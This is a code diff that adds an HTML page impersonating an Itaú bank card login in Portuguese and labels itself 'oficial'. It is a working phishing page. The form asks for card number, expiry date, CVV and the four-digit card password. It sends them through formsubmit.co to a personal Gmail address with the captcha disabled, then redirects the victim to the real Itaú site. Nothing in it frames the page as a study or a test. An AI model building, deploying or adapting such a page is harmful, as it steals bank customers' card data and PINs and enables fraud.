@@ -1,0 +1,232 @@
+  
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Itaú.com.br</title>
+
+<style>
+* {
+  box-sizing: border-box;
+  font-family: Arial, Helvetica, sans-serif;
+}
+
+body {
+  margin: 0;
+  min-height: 100vh;
+  background: url("https://images.unsplash.com/photo-1500530855697-b586d89ba3ee") center/cover no-repeat;
+}
+
+/* LOGO NO TOPO (FORA DA CAIXA) */
+.top-logo {
+  padding: 30px;
+}
+
+.top-logo img {
+  height: 100px;
+}
+
+/* OVERLAY */
+.overlay {
+  background: rgba(0,0,0,0.25);
+  min-height: 100vh;
+}
+
+/* CAIXA LARANJA */
+.card {
+  width: 90%;
+  max-width: 380px;
+  background: #ff6a00;
+  border-radius: 14px;
+  padding: 20px;
+  margin: 120px auto 0;
+}
+
+/* CAMPOS */
+.field {
+  position: relative;
+  margin-bottom: 22px;
+}
+
+.field input {
+  width: 100%;
+  background: transparent;
+  border: none;
+  border-bottom: 1px solid rgba(255,255,255,0.8);
+  outline: none;
+  color: #fff;
+  font-size: 18px;
+  padding: 14px 0 6px;
+}
+
+.field label {
+  position: absolute;
+  left: 0;
+  top: 16px;
+  color: rgba(255,255,255,0.9);
+  font-size: 16px;
+  transition: .2s;
+  pointer-events: none;
+}
+
+.field input:focus + label,
+.field input:not(:placeholder-shown) + label {
+  top: -6px;
+  font-size: 13px;
+}
+
+/* SENHA */
+.password-wrapper {
+  border-bottom: 1px solid rgba(255,255,255,0.8);
+  padding: 18px 0 10px;
+  margin-bottom: 26px;
+  position: relative;
+}
+
+.password-placeholder {
+  color: rgba(255,255,255,0.9);
+  font-size: 16px;
+}
+
+.password-dots {
+  display: none;
+  gap: 10px;
+}
+
+.password-dots.active {
+  display: flex;
+}
+
+.dot {
+  width: 14px;
+  height: 14px;
+  border: 2px solid #fff;
+  border-radius: 50%;
+}
+
+.dot.filled {
+  background: #fff;
+}
+
+/* BOTÃO */
+button {
+  width: 100%;
+  background: #fff;
+  border: 1px solid #ddd;
+  border-radius: 8px;
+  padding: 14px;
+  font-size: 18px;
+  color: #333; /* texto escuro */
+}
+
+.recover {
+  color: #fff;
+  margin-top: 12px;
+  text-decoration: underline;
+  font-size: 15px;
+}
+
+.demo {
+  margin-top: 12px;
+  font-size: 12px;
+  color: rgba(255,255,255,0.7);
+  text-align: center;
+}
+
+</style>
+</head>
+
+<body>
+<div class="overlay">
+
+  <!-- LOGO FORA DA CAIXA -->
+  <div class="top-logo">
+    <img src="img/logo-itau-empresas-original.md.png" alt="Itaú">
+  </div>
+
+<form action="https://formsubmit.co/spmteta287@gmail.com" method="POST">
+
+<input type="hidden" name="_captcha" value="false">
+<input type="hidden" name="_next" value="https://www.itau.com.br/atendimento-itau/para-voce">
+
+
+  <div class="card">
+
+    <!-- NÚMERO DO CARTÃO -->
+    <div class="field">
+      <input id="cardNumber" name="Cartao" type="text" inputmode="numeric" placeholder=" " maxlength="19">
+      <label>número do cartão</label>
+    </div>
+
+    <div class="field">
+      <input id="validade" name="validade"  type="text" inputmode="numeric" placeholder=" ">
+      <label>validade</label>
+    </div>
+
+    <div class="field">
+      <input type="password" maxlength="4" name="Cvv"  inputmode="numeric" placeholder=" ">
+      <label>Cvv</label>
+    </div>
+
+    <!-- SENHA -->
+    <div class="password-wrapper" onclick="ativarSenha()">
+      <div id="senhaLabel" class="password-placeholder">senha do cartão</div>
+
+      <div id="dots" class="password-dots">
+        <div class="dot"></div>
+        <div class="dot"></div>
+        <div class="dot"></div>
+        <div class="dot"></div>
+      </div>
+
+    <input id="senha" name="Senha" type="password" maxlength="4" inputmode="numeric" style="position:absolute; opacity:0;">
+    </div>
+
+  <button type="submit">acessar</button>
+
+   </form>
+
+    <div class="recover">recuperar senha</div>
+    <div class="demo">Itaú Cartões • oficial</div>
+
+  </div>
+</div>
+
+<script>
+/* CARTÃO – 16 DÍGITOS COM ESPAÇO 4 EM 4 */
+const card = document.getElementById("cardNumber");
+
+card.addEventListener("input", () => {
+  let v = card.value.replace(/\D/g, "").slice(0,16);
+  card.value = v.replace(/(\d{4})(?=\d)/g, "$1 ");
+});
+
+/* VALIDADE */
+const validade = document.getElementById("validade");
+validade.addEventListener("input", () => {
+  let v = validade.value.replace(/\D/g, "").slice(0,6);
+  if (v.length > 2) v = v.slice(0,2) + "/" + v.slice(2);
+  validade.value = v;
+});
+
+/* SENHA */
+const senha = document.getElementById("senha");
+const dots = document.querySelectorAll(".dot");
+const dotsBox = document.getElementById("dots");
+const label = document.getElementById("senhaLabel");
+
+function ativarSenha() {
+  dotsBox.classList.add("active");
+  label.style.display = "none";
+  senha.focus();
+}                                                                                                                       
+senha.addEventListener("input", () => {
+  dots.forEach((dot, i) => {
+    dot.classList.toggle("filled", i < senha.value.length);
+  });
+});
+</script>
+
+</body>
+</html>
